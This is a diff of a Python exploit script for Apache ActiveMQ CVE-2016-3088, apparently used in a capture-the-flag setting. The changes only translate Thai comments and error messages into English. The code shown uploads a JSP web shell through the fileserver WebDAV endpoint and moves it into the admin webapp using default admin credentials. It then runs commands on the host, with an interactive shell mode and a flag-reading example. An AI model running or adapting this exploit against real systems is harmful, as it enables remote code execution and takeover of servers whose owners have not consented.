@@ -1,21 +1,21 @@
 #!/usr/bin/env python3
 """Apache ActiveMQ CVE-2016-3088 - fileserver PUT + MOVE -> JSP RCE.
 
-ActiveMQ < 5.14 : webapp ``fileserver`` เป็น WebDAV ที่เขียนไฟล์ได้ และ Jetty
-ยอมให้ ``MOVE`` ไฟล์ไปที่ ``file://`` path อื่น (เช่น webapps/admin) -> วาง JSP
-แล้วรันคำสั่งบนเครื่องได้
+ActiveMQ < 5.14 : the ``fileserver`` webapp is a writable WebDAV store, and Jetty
+allows ``MOVE`` to another ``file://`` path (e.g. webapps/admin) -> drop a JSP
+and run commands on the host.
 
-ตัวอย่าง
--------
+Examples
+--------
 python tools/activemq_cve_2016_3088.py --url http://target:8161 --user admin --pass admin --cmd id
 python tools/activemq_cve_2016_3088.py --url http://target:8161 --user admin --pass admin --cmd "cat /tmp/flag_*.txt"
 python tools/activemq_cve_2016_3088.py --url http://target:8161 --user admin --pass admin --shell
 python tools/activemq_cve_2016_3088.py --url http://target:8161 --user admin --pass admin --cmd id \
     --webapps /opt/apache-activemq/webapps
 
-หมายเหตุ:
-- PUT ไฟล์ .jsp มักถูกบังคับ Basic Auth (401) แม้ .txt จะไม่ต้อง -> ส่ง auth ทุกครั้ง
-- ถ้า MOVE ตอบ 500 แปลว่า path ปลายทางไม่มีจริง สคริปต์จะไล่ candidate ให้
+Notes:
+- PUT of a .jsp file is often forced to use Basic Auth (401) even when .txt is not -> send auth every time
+- A 500 on MOVE means the destination path does not exist; the script tries candidates automatically
 """
 
 import argparse
@@ -28,7 +28,7 @@ import sys
 try:
     import requests
 except ImportError:
-    sys.exit("ต้องติดตั้ง requests ก่อน: pip install requests")
+    sys.exit("requests is required: pip install requests")
 
 try:
     sys.stdout.reconfigure(encoding="utf-8")
@@ -75,12 +75,12 @@ def move(session, url, src, dest):
 
 
 def find_webapps(session, url):
-    """PUT ไฟล์ txt แล้ว MOVE ไป admin ของแต่ละ candidate -> 204 = ถูก"""
+    """PUT a txt file then MOVE it into each candidate's admin dir -> 204 = correct"""
     name = "probe_%s.txt" % token()
     body = ("probe-%s" % name).encode()
     r = put(session, url, "/fileserver/" + name, body)
     if r.status_code not in (200, 201, 204):
-        print("[-] PUT ลง /fileserver ไม่ได้: %s" % r.status_code)
+        print("[-] cannot PUT to /fileserver: %s" % r.status_code)
         return None, None
     src = "/fileserver/" + name
     for base in CANDIDATES:
@@ -91,10 +91,10 @@ def find_webapps(session, url):
             if chk.status_code == 200 and body.decode() in chk.text:
                 print("[+] webapps = %s" % base)
                 return base, name
-        # ถ้า MOVE สำเร็จแต่ไฟล์ไม่อยู่ ให้ PUT ใหม่รอบหน้า
+        # MOVE can succeed while the file is absent; re-PUT for the next attempt
         if r.status_code not in (200, 201, 204):
             put(session, url, "/fileserver/" + name, body)
-    print("[-] หา webapps path ไม่เจอ (ลอง --webapps /path/webapps)")
+    print("[-] webapps path not found (try --webapps /path/webapps)")
     return None, name
 
 
@@ -102,12 +102,12 @@ def deploy(session, url, webapps):
     jsp = "sec_%s.jsp" % token()
     r = put(session, url, "/fileserver/" + jsp, JSP.encode())
     if r.status_code not in (200, 201, 204):
-        print("[-] PUT .jsp ไม่ผ่าน: %s (ต้องมีสิทธิ์ admin?)" % r.status_code)
+        print("[-] PUT .jsp failed: %s (need admin rights?)" % r.status_code)
         return None
     dest = "file://%s/admin/%s" % (webapps, jsp)
     r = move(session, url, "/fileserver/" + jsp, dest)
     if r.status_code not in (200, 201, 204):
-        print("[-] MOVE .jsp ไม่ผ่าน: %s" % r.status_code)
+        print("[-] MOVE .jsp failed: %s" % r.status_code)
         return None
     print("[+] JSP deployed: %s/admin/%s" % (url, jsp))
     return jsp
@@ -129,8 +129,8 @@ def main():
     ap.add_argument("--user", default="admin")
     ap.add_argument("--pass", dest="password", default="admin")
     ap.add_argument("--cmd", default="id")
-    ap.add_argument("--shell", action="store_true", help="อ่านคำสั่งจาก stdin วนไปเรื่อยๆ")
-    ap.add_argument("--webapps", help="path ของ webapps บนเครื่อง เช่น /opt/activemq/webapps")
+    ap.add_argument("--shell", action="store_true", help="read commands from stdin in a loop")
+    ap.add_argument("--webapps", help="webapps path on the host, e.g. /opt/activemq/webapps")
     args = ap.parse_args()
 
     url = args.url.rstrip("/")
@@ -141,18 +141,18 @@ def main():
     chk = session.get(url + "/admin/", timeout=20)
     print("[*] /admin/ -> HTTP %s" % chk.status_code)
     if chk.status_code == 401:
-        raise SystemExit("[-] auth ไม่ผ่าน (ลอง --user/--pass)")
+        raise SystemExit("[-] auth failed (try --user/--pass)")
 
     if args.webapps:
         webapps = args.webapps.rstrip("/")
     else:
         webapps, _ = find_webapps(session, url)
         if not webapps:
-            raise SystemExit("[-] ระบุ --webapps เอง")
+            raise SystemExit("[-] pass --webapps yourself")
 
     jsp = deploy(session, url, webapps)
     if not jsp:
-        raise SystemExit("[-] deploy JSP ไม่สำเร็จ")
+        raise SystemExit("[-] JSP deploy failed")
 
     if args.shell:
         try:
